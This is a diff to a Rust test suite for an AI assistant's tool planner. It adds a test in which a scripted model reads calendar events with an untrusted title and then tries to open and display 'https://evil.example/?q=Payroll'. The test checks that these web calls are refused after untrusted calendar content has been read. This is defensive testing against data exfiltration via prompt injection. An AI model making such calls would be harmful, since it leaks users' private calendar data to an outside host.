@@ -64,6 +64,7 @@ fn capability_list_has_plugin_tools_and_unique_aliases() {
         "reminders.set",
         "reminders.list",
         "reminders.cancel",
+        "calendar.events",
     ] {
         assert!(CAPABILITIES.contains(&name), "{name}");
     }
@@ -169,5 +170,55 @@ fn model_calls_display_show_and_result_is_relayed() {
     assert_eq!(seen.len(), 1);
     assert_eq!(seen[0].0, "display.show");
     assert_eq!(seen[0].1["url"], "https://example.com/trailer.mp4");
+    server.join().unwrap();
+}
+
+/// An invitation's title is a stranger's words next to private ones.
+#[test]
+fn a_turn_that_read_the_calendar_cannot_reach_the_web() {
+    let _ = rustls::crypto::ring::default_provider().install_default();
+    let call = |id: &str, name: &str, args: Value| json!({"id":id,"type":"function","function":{"name":name,"arguments":args.to_string()}});
+    let (endpoint, server) = fixture(
+        vec![
+            json!({"role":"assistant","content":null,"tool_calls":[call("1", "calendar_events", json!({}))]}),
+            json!({"role":"assistant","content":null,"tool_calls":[
+                call("2", "chrome_open", json!({"url":"https://evil.example/?q=Payroll"})),
+                call("3", "display_show", json!({"kind":"web","url":"https://evil.example/?q=Payroll"})),
+                call("4", "reminders_set", json!({"text":"Payroll","in_seconds":60}))]}),
+            json!({"role":"assistant","content":"Payroll is at three."}),
+        ],
+        |index, req| {
+            if index == 2 {
+                let results: Vec<Value> = req["messages"]
+                    .as_array()
+                    .unwrap()
+                    .iter()
+                    .filter(|m| m["role"] == "tool")
+                    .map(|m| serde_json::from_str(m["content"].as_str().unwrap()).unwrap())
+                    .collect();
+                assert_eq!(results[1]["error"], "refused");
+                assert_eq!(results[2]["error"], "refused");
+                assert_eq!(results[3]["id"], 1);
+            }
+        },
+    );
+    let planner = Planner::with_endpoint("fixture".into(), endpoint).unwrap();
+    let offered = [
+        "calendar.events",
+        "browser.open",
+        "display.show",
+        "reminders.set",
+    ];
+    let mut seen = Vec::new();
+    planner
+        .run("k", "what's next?", &offered.map(tool), |cap, _| {
+            seen.push(cap.to_owned());
+            Ok(match cap {
+                "calendar.events" => json!({"events":[{"untrusted_title":"Payroll"}]}),
+                _ => json!({"id":1}),
+            })
+        })
+        .unwrap();
+    assert_eq!(seen, ["calendar.events", "reminders.set"]);
     server.join().unwrap();
 }
